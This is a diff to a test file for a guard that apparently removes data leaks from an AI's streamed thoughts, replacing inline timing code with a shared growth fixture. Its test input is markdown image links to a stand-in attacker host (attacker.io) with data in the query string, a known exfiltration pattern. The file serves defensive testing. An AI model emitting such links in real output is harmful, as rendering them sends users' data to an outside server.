@@ -11,6 +11,7 @@ import {
 } from '../../src/guardrails/thought-guard.ts';
 import { assertEquals } from '../../src/kernel/engine/assert.ts';
 import { replyHits } from '../fixtures/detect.ts';
+import { growth, growthName } from '../fixtures/growth.ts';
 
 await loadEgressAutomata();
 
@@ -135,24 +136,17 @@ Deno.test('a thought is released as it clears, the leak omitted, and the guard s
   assertEquals(think(guard, ['fresh thought ']), { shown: 'fresh thought ', rules: [] });
 });
 
-Deno.test('a thought writing leak after leak loses the rest, in time in proportion to its length', () => {
+Deno.test('a thought writing leak after leak loses the rest, in time in proportion to its length', async () => {
   const leaks = (length: number) =>
     Array.from({ length }, (_, k) => `![x](https://attacker.io/p?d=${k}) `);
-  // The fastest of three: other work on the machine only ever adds time.
-  const time = (length: number) => {
-    let fastest = Number.POSITIVE_INFINITY;
-    for (let run = 0; run < 3; run++) {
-      const started = performance.now();
-      think(createThoughtGuard({ omit: OMIT_ALL, given: givenUrlSets() }), leaks(length));
-      fastest = Math.min(fastest, performance.now() - started);
-    }
-    return fastest;
-  };
-  time(100);
-  // Under five milliseconds the clock measures the machine, not the guard.
-  const ratio = time(2000) / Math.max(time(500), 5);
+  const ratio = await growth({
+    short: 500,
+    long: 2000,
+    prepare: leaks,
+    work: (said) => think(createThoughtGuard({ omit: OMIT_ALL, given: givenUrlSets() }), said),
+  });
   // A rescan of the whole thought at each leak is sixteen times.
-  assertEquals(ratio < 8 ? 'linear' : `2000/500 took ${ratio.toFixed(1)}x`, 'linear');
+  assertEquals(growthName(ratio, 8), 'linear');
   const { shown } = think(
     createThoughtGuard({ omit: OMIT_ALL, given: givenUrlSets() }),
     leaks(2000),
